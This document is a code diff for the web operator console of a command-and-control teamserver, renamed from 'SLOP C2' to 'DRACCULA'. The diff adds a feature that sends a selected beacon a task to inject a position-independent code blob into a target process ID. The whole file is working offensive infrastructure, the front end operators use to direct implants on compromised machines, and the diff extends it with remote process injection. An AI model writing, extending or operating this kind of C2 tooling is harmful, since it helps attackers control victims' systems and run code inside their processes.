@@ -3,7 +3,7 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>SLOP C2</title>
+<title>DRACCULA</title>
 <style>
 :root { --bg:#0d0a0b; --panel:#151012; --panel2:#1e1417; --border:#3a2429; --fg:#d7e0ee; --muted:#7f8ea8; --accent:#ff4d4d; --ok:#38d39f; --warn:#f5b942; --err:#ff5c72; --mono: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; }
 * { box-sizing:border-box; }
@@ -70,7 +70,7 @@ td.state { white-space:nowrap; }
 
 <div id="login">
   <form class="card" id="loginForm">
-    <h1>SLOP C2</h1>
+    <h1>DRACCULA</h1>
     <div class="sub">KCP/UDP teamserver · operator console</div>
     <div class="field"><label>Operator</label><input id="user" type="text" autocomplete="username" value="alpha" required></div>
     <div class="field"><label>Password</label><input id="pass" type="password" autocomplete="current-password" required></div>
@@ -81,7 +81,7 @@ td.state { white-space:nowrap; }
 
 <div id="app" class="hidden">
   <header>
-    <h1>SLOP C2</h1>
+    <h1>DRACCULA</h1>
     <span class="pill" id="who"></span>
     <span class="pill ok" id="connState">live</span>
     <span class="spacer"></span>
@@ -133,6 +133,11 @@ td.state { white-space:nowrap; }
         <div class="row">
           <input id="picFile" type="file">
           <button id="picBtn">run pic</button>
+        </div>
+        <div class="row">
+          <input id="injectPid" type="text" placeholder="target PID" style="max-width:120px">
+          <input id="injectFile" type="file">
+          <button id="injectBtn">inject pic</button>
         </div>
         <div class="row">
           <input id="sleepMs" type="text" placeholder="sleep ms" value="5000" style="max-width:110px">
@@ -370,6 +375,23 @@ $('upBtn').onclick = async () => {
   const buf = new Uint8Array(await f.arrayBuffer());
   if (buf.length > 300000) { logConsole('file too large for single KCP message (>300000 bytes)', '#ff5c72'); return; }
   await runTask('upload', remote, b64encBytes(buf), 'upload ' + f.name + ' -> ' + remote);
+};
+
+$('injectBtn').onclick = async () => {
+  if (!selected) { logConsole('no beacon selected', '#ff5c72'); return; }
+  const pid = $('injectPid').value.trim();
+  const f = $('injectFile').files[0];
+  if (!pid || !f) { logConsole('enter a target PID and choose a PIC blob', '#ff5c72'); return; }
+  const buf = new Uint8Array(await f.arrayBuffer());
+  if (buf.length > 300000) { logConsole('PIC blob too large for single KCP message (>300000 bytes)', '#ff5c72'); return; }
+  $('taskState').textContent = 'queuing...';
+  try {
+    const j = await api('/api/task', { method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({ token, beacon: selected, op:'inject', arg1: b64encStr(pid), arg2: b64encBytes(buf) }) });
+    const tid = j.task_id;
+    $('taskState').textContent = `task ${tid} (inject pid ${pid}) running...`;
+    logConsole(`[task ${tid}] inject ${f.name} (${buf.length} bytes) -> pid ${pid}`, '#7f8ea8');
+    await waitTask(tid);
+  } catch (e) { $('taskState').textContent = 'error'; logConsole('task error: ' + e.message, '#ff5c72'); }
 };
 
 $('picBtn').onclick = async () => {
